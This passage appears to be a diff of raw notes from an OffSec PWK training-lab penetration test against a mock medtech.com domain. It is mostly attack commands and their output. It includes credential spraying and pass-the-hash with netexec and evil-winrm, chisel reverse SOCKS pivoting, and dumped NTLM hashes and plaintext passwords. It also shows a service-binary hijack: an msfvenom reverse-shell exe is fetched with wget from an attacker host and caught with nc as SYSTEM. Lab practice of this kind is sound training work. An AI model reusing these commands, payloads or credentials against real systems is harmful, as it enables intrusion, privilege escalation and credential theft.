@@ -188,8 +188,23 @@ Admin                    Administrator            cloudbase-init
 DefaultAccount           Guest                    offsec    
 
 wget http://192.168.45.213/mimikatz.exe -o m.exe
-//cannot run mimikatz.exe on the target.
+//cannot run mimikatz.exe on the target
 
+//11  FILES02
+─$ proxychains4 netexec smb  172.16.115.11 -u user.txt -p pass.txt
+SMB         172.16.115.11   445    FILES02          [+] medtech.com\joe:Flowers1 (Pwn3d!)
+
+─$ proxychains4 evil-winrm -i 172.16.115.11 -u joe -p 'Flowers1'
+
+*Evil-WinRM* PS C:\Users\joe> whoami /groups
+
+GROUP INFORMATION
+-----------------
+
+Group Name                           Type             SID          Attributes
+==================================== ================ ============ ===============================================================
+Everyone                             Well-known group S-1-1-0      Mandatory group, Enabled by default, Enabled group
+BUILTIN\Administrators  
 
 
 
@@ -245,10 +260,228 @@ SMB         172.16.163.11   445    FILES02          [-] medtech.com\offsec:passw
 ┌──(ed㉿kali)-[/tmp]
 └─$ /usr/bin/chisel server -port 8002 --reverse
 
- evil-winrm -i 192.168.149.121 -u Administrator -H 'b2c03054c306ac8fc5f9d188710b0168
+
+evil-winrm -i 192.168.149.121 -u Administrator -H 'b2c03054c306ac8fc5f9d188710b0168'
+
 *Evil-WinRM* PS C:\temp> .\chisel.exe client 192.168.45.203:8002 R:socks
 
 
 proxychains4 evil-winrm -i 172.16.149.11 -u joe -p Flowers1
 
 Backup      goomba                       6872 Backup Completed. NTLM: 8e9e1516818ce4e54247e71e71b5f436
+
+C:\Users\joe\Documents> whoami /priv
+
+SeImpersonatePrivilege      
+
+*Evil-WinRM* PS C:\Users\joe> whoami /groups
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.222.11:5985  ...  OK
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.222.11:5985  ...  OK
+
+GROUP INFORMATION
+-----------------
+
+Group Name                           Type             SID          Attributes
+==================================== ================ ============ ===============================================================
+Everyone                             Well-known group S-1-1-0      Mandatory group, Enabled by default, Enabled group
+BUILTIN\Administrators               Alias            S-1-5-32-544 Mandatory group, Enabled by default, Enabled group, Group owner
+
+got user and root of 11
+
+*Evil-WinRM* PS C:\Users\joe\documents> type fileMonitorBackup.log
+
+goomba                       6872 Backup Completed. NTLM: 8e9e1516818ce4e54247e71e71b5f436
+daisy                        6872 Backup Completed. NTLM: abf36048c1cf88f5603381c5128feb8e
+toad                         6872 Backup Completed. NTLM: 5be63a865b65349851c1f11a067a3068
+wario                        6872 Backup Completed. NTLM: fdf36048c1cf88f5630381c5e38feb8e  Mushroom!
+
+
+
+
+//10
+─$ proxychains4 nmap -sT -p 445,139,5985,22,3389 172.16.222.10 -Pn
+[proxychains] config file found: /etc/proxychains4.conf
+[proxychains] preloading /usr/lib/x86_64-linux-gnu/libproxychains.so.4
+[proxychains] DLL init: proxychains-ng 4.17
+[proxychains] DLL init: proxychains-ng 4.17
+[proxychains] DLL init: proxychains-ng 4.17
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-12-01 09:44 -0500
+Nmap scan report for 172.16.222.10 (172.16.222.10)
+Host is up (0.00043s latency).
+
+PORT     STATE SERVICE
+22/tcp   open  ssh
+139/tcp  open  netbios-ssn
+445/tcp  open  microsoft-ds
+3389/tcp open  ms-wbt-server
+5985/tcp open  wsman
+
+└─$ proxychains4 netexec smb  172.16.222.10 -u wario -H 'fdf36048c1cf88f5630381c5e38feb8e'
+[proxychains] config file found: /etc/proxychains4.conf
+[proxychains] preloading /usr/lib/x86_64-linux-gnu/libproxychains.so.4
+[proxychains] DLL init: proxychains-ng 4.17
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.222.10:445  ...  OK
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.222.10:445  ...  OK
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.222.10:135  ...  OK
+SMB         172.16.222.10   445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:medtech.com) (signing:True) (SMBv1:None)
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.222.10:445  ...  OK
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.222.10:445  ...  OK
+SMB         172.16.222.10   445    DC01             [+] medtech.com\wario:fdf36048c1cf88f5630381c5e38feb8e 
+
+$ proxychains4 evil-winrm -i  172.16.222.10 -u wario -H 'fdf36048c1cf88f5630381c5e38feb8e'
+
+
+
+//83 PWN
+proxychains4 evil-winrm -i  172.16.222.83 -u wario -p 'Mushroom!'
+
+winPeas
+
+auditTracker(auditTracker)[C:\DevelopmentExecutables\auditTracker.exe] - Autoload - isDotNet
+    File Permissions: Everyone [Allow: AllAccess], Authenticated Users [Allow: WriteData/CreateFiles]
+    Possible DLL Hijacking in binary folder: C:\DevelopmentExecutables (Everyone [Allow: AllAccess], Authenticated Users [Allow: WriteData/CreateFiles])
+
+sc.exe start auditTracker
+
+*Evil-WinRM* PS C:\DevelopmentExecutables> net user
+
+User accounts for \\
+
+-------------------------------------------------------------------------------
+Admin                    Administrator            cloudbase-init
+DefaultAccount           ed                       Guest
+offsec                   WDAGUtilityAccount
+The command completed with one or more errors.
+
+ÍÍÍÍÍÍÍÍÍÍ¹ Ever logged users
+    MEDTECH\Administrator
+    MEDTECH\yoshi
+    MEDTECH\wario
+    MEDTECH\joe
+    FILES02\Administrator
+    FILES02\cloudbase-init
+
+
+msfvenom -p windows/shell_reverse_tcp LHOST=192.168.45.219 LPORT=4444 EXITFUNC=thread -f exe -o a.exe 
+
+*Evil-WinRM* PS C:\DevelopmentExecutables> wget http://192.168.45.219/a.exe -o auditTracker.exe
+
+*Evil-WinRM* PS C:\DevelopmentExecutables> sc.exe start auditTracker
+
+└─$ nc -nvlp 4444            
+listening on [any] 4444 ...
+connect to [192.168.45.219] from (UNKNOWN) [192.168.222.121] 64959
+Microsoft Windows [Version 10.0.22000.978]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>whoami
+whoami
+nt authority\system
+$ip = "<Target_IP>"
+1..1024 | ForEach-Object {
+    $tcp = New-Object System.Net.Sockets.TcpClient
+    if ($tcp.BeginConnect($ip, $_, $null, $null).AsyncWaitHandle.WaitOne(100, $false)) {
+        Write-Host "[+] Port $_ is OPEN" -ForegroundColor Green
+    }
+    $tcp.Close()
+}
+
+//82 CLIENT01   
+└─$ proxychains4 netexec smb  172.16.115.82 -u yoshi -p pass.txt
+
+SMB         172.16.115.82   445    CLIENT01         [+] medtech.com\yoshi:Mushroom! (Pwn3d!)
+
+*Evil-WinRM* PS C:\Users\yoshi> whoami /groups
+
+GROUP INFORMATION
+-----------------
+
+Group Name                           Type             SID          Attributes
+==================================== ================ ============ ===============================================================
+Everyone                             Well-known group S-1-1-0      Mandatory group, Enabled by default, Enabled group
+BUILTIN\Administrators    
+
+
+//12 
+*Evil-WinRM* PS C:\Users\joe\Documents> $ip = "172.16.115.12"
+389,22,5985,3389 | ForEach-Object {
+    $tcp = New-Object System.Net.Sockets.TcpClient
+    if ($tcp.BeginConnect($ip, $_, $null, $null).AsyncWaitHandle.WaitOne(100, $false)) {
+        Write-Host "[+] Port $_ is OPEN" -ForegroundColor Green
+    }
+    $tcp.Close()
+}
+ 
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.115.11:5985  ...  OK
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.115.11:5985  ...  OK
+[+] Port 5985 is OPEN
+[+] Port 3389 is OPEN
+
+─$ sudo proxychains4 remmina   
+
+
+
+
+//13 PROD01
+
+└─$  proxychains4 netexec smb  172.16.115.13 -u leon -p 'rabbit:)'
+
+SMB         172.16.115.13   445    PROD01           [+] medtech.com\leon:rabbit:) (Pwn3d!)
+
+└─$ proxychains4 evil-winrm -i  172.16.115.13 -u leon -p 'rabbit:)'
+
+*Evil-WinRM* PS C:\Users\leon> whoami /groups
+
+GROUP INFORMATION
+-----------------
+
+Group Name                                     Type             SID                                         Attributes
+============================================== ================ =========================================== ===============================================================
+Everyone                                       Well-known group S-1-1-0                                     Mandatory group, Enabled by default, Enabled group
+BUILTIN\Users                                  Alias            S-1-5-32-545                                Mandatory group, Enabled by default, Enabled group
+BUILTIN\Administrators   
+
+
+//10 DC01
+└─$ proxychains4 netexec smb  172.16.115.10 -u leon -p 'rabbit:)'
+
+SMB         172.16.115.10   445    DC01             [+] medtech.com\leon:rabbit:) (Pwn3d!)
+
+*Evil-WinRM* PS C:\Users\leon\Documents> whoami /groups
+
+GROUP INFORMATION
+-----------------
+
+Group Name                                     Type             SID                                         Attributes
+============================================== ================ =========================================== ===============================================================
+Everyone                                       Well-known group S-1-1-0                                     Mandatory group, Enabled by default, Enabled group
+BUILTIN\Users                                  Alias            S-1-5-32-545                                Mandatory group, Enabled by default, Enabled group
+BUILTIN\Pre-Windows 2000 Compatible Access     Alias            S-1-5-32-554                                Mandatory group, Enabled by default, Enabled group
+BUILTIN\Administrators       
+
+*Evil-WinRM* PS C:\Users\Administrator\desktop> type credentials.txt
+web01: offsec/century62hisan51
+
+
+
+
+//120 web01
+
+*Evil-WinRM* PS C:\temp> $ip = "192.168.115.120"
+389,22,5985,3389 | ForEach-Object {
+    $tcp = New-Object System.Net.Sockets.TcpClient
+    if ($tcp.BeginConnect($ip, $_, $null, $null).AsyncWaitHandle.WaitOne(100, $false)) {
+        Write-Host "[+] Port $_ is OPEN" -ForegroundColor Green
+    }
+    $tcp.Close()
+}
+ 
+[+] Port 22 is OPEN
+
+└─$ proxychains4 ssh offsec@192.168.115.120
+
+offsec@lab-pwk2-student-challenge1-120-web01-241-065:~$ id
+uid=1000(offsec) gid=1000(offsec) groups=1000(offsec),24(cdrom),25(floppy),27(sudo),29(audio),30(dip),44(video),46(plugdev),108(netdev)
+offsec@lab-pwk2-student-challenge1-120-web01-241-065:~$ sudo su
+sudo: unable to resolve host lab-pwk2-student-challenge1-120-web01-241-065: Name or service not known
+root@lab-pwk2-student-challenge1-120-web01-241-065:/home/offsec# 
